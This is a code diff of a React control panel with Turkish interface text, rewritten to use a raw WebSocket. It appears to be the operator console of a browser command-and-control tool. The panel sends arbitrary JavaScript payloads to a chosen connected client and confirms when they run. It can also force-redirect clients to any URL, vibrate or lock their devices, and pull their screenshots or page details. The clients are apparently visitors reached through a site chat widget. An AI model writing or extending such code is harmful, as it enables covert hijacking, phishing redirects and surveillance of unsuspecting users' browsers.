@@ -1,5 +1,4 @@
 import React, { useState, useEffect, useRef } from 'react';
-import { io, Socket } from 'socket.io-client';
 import { Card, CardContent, CardHeader, CardTitle } from '@/components/ui/card';
 import { Button } from '@/components/ui/button';
 import { Input } from '@/components/ui/input';
@@ -20,7 +19,7 @@ interface ConnectedClient {
 }
 
 export default function ControlPanel() {
-  const [socket, setSocket] = useState<Socket | null>(null);
+  const [ws, setWs] = useState<WebSocket | null>(null);
   const [clients, setClients] = useState<ConnectedClient[]>([]);
   const [selectedClient, setSelectedClient] = useState<string | null>(null);
   const [password, setPassword] = useState('');
@@ -28,55 +27,80 @@ export default function ControlPanel() {
   const [payload, setPayload] = useState('');
   const [redirectUrl, setRedirectUrl] = useState('');
   const { toast } = useToast();
+  const wsRef = useRef<WebSocket | null>(null);
 
   useEffect(() => {
     if (!isAuthenticated) return;
 
-    const socketConnection = io({
-      query: { isControl: 'true' }
-    });
-
-    socketConnection.on('connect', () => {
-      console.log('Control panel connected');
-      socketConnection.emit('joinControl');
-    });
-
-    socketConnection.on('connectedClients', (clientList: ConnectedClient[]) => {
-      console.log('[DEBUG Control Panel] Received clients:', clientList);
-      setClients(clientList.filter(c => c.isOnline).reverse());
-    });
-
-    // Chat.js kullanıcılarını yoksay
-    socketConnection.on('connectedUsers', (userList: any[]) => {
-      console.log('[DEBUG Control Panel] Ignoring chat users:', userList.length);
-      // Bunu yoksay, sadece connectedClients'i kullan
-    });
-
-    socketConnection.on('clientScreenshot', (data: { clientId: string, screenshot: string }) => {
+    const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
+    const wsUrl = `${protocol}//${window.location.host}/control-ws?panel=true`;
+    
+    const websocket = new WebSocket(wsUrl);
+    
+    websocket.onopen = () => {
+      console.log('[Control Panel] WebSocket connected');
       toast({
-        title: "Ekran görüntüsü alındı",
-        description: `${data.clientId} için ekran görüntüsü alındı`,
+        title: "Bağlantı kuruldu",
+        description: "Control sistemine bağlandı",
       });
-      // Screenshot'u yeni sekmede aç
-      const win = window.open();
-      if (win) {
-        win.document.write(`<img src="${data.screenshot}" style="max-width:100%;" />`);
+    };
+    
+    websocket.onmessage = (event) => {
+      try {
+        const data = JSON.parse(event.data);
+        console.log('[Control Panel] Received:', data.type);
+        
+        switch(data.type) {
+          case 'connectedClients':
+            console.log('[Control Panel] Clients:', data.data);
+            setClients(data.data);
+            break;
+            
+          case 'widgetResponse':
+            if (data.data.type === 'payloadExecuted') {
+              toast({
+                title: data.data.success ? "Payload başarılı" : "Payload hatası",
+                description: data.data.success ? "Kod başarıyla çalıştırıldı" : data.data.error,
+                variant: data.data.success ? "default" : "destructive",
+              });
+            } else if (data.data.type === 'screenshotData') {
+              toast({
+                title: "Ekran bilgisi alındı",
+                description: `${data.data.title} - ${data.data.url}`,
+              });
+            }
+            break;
+        }
+      } catch (error) {
+        console.error('[Control Panel] Message error:', error);
       }
-    });
-
-    socketConnection.on('controlAuthRequired', () => {
-      setIsAuthenticated(false);
+    };
+    
+    websocket.onerror = (error) => {
+      console.error('[Control Panel] WebSocket error:', error);
       toast({
-        title: "Yetkilendirme gerekli",
-        description: "Lütfen tekrar giriş yapın",
+        title: "Bağlantı hatası",
+        description: "WebSocket bağlantısı kurulamadı",
         variant: "destructive",
       });
-    });
-
-    setSocket(socketConnection);
+    };
+    
+    websocket.onclose = () => {
+      console.log('[Control Panel] WebSocket disconnected');
+      toast({
+        title: "Bağlantı kesildi",
+        description: "Control sisteminden bağlantı kesildi",
+        variant: "destructive",
+      });
+    };
+    
+    setWs(websocket);
+    wsRef.current = websocket;
 
     return () => {
-      socketConnection.disconnect();
+      if (websocket.readyState === WebSocket.OPEN) {
+        websocket.close();
+      }
     };
   }, [isAuthenticated, toast]);
 
@@ -97,12 +121,13 @@ export default function ControlPanel() {
   };
 
   const sendPayload = () => {
-    if (!socket || !selectedClient || !payload) return;
+    if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient || !payload) return;
     
-    socket.emit('sendControlPayload', {
+    ws.send(JSON.stringify({
+      type: 'sendPayload',
       clientId: selectedClient,
       payload: payload
-    });
+    }));
     
     toast({
       title: "Payload gönderildi",
@@ -111,13 +136,14 @@ export default function ControlPanel() {
   };
 
   const redirectClient = () => {
-    if (!socket || !selectedClient || !redirectUrl) return;
+    if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient || !redirectUrl) return;
     
     const code = `window.location.href = '${redirectUrl}';`;
-    socket.emit('sendControlPayload', {
+    ws.send(JSON.stringify({
+      type: 'sendPayload',
       clientId: selectedClient,
       payload: code
-    });
+    }));
     
     toast({
       title: "Yönlendirme başlatıldı",
@@ -126,9 +152,12 @@ export default function ControlPanel() {
   };
 
   const vibrateClient = () => {
-    if (!socket || !selectedClient) return;
+    if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient) return;
     
-    socket.emit('vibrateControl', { clientId: selectedClient });
+    ws.send(JSON.stringify({
+      type: 'vibrate',
+      clientId: selectedClient
+    }));
     
     toast({
       title: "Titreşim gönderildi",
@@ -137,9 +166,12 @@ export default function ControlPanel() {
   };
 
   const lockClient = () => {
-    if (!socket || !selectedClient) return;
+    if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient) return;
     
-    socket.emit('lockControl', { clientId: selectedClient });
+    ws.send(JSON.stringify({
+      type: 'lock',
+      clientId: selectedClient
+    }));
     
     toast({
       title: "Client kilitlendi",
@@ -148,9 +180,12 @@ export default function ControlPanel() {
   };
 
   const requestScreenshot = () => {
-    if (!socket || !selectedClient) return;
+    if (!ws || ws.readyState !== WebSocket.OPEN || !selectedClient) return;
     
-    socket.emit('requestControlScreenshot', { clientId: selectedClient });
+    ws.send(JSON.stringify({
+      type: 'screenshot',
+      clientId: selectedClient
+    }));
     
     toast({
       title: "Ekran görüntüsü istendi",
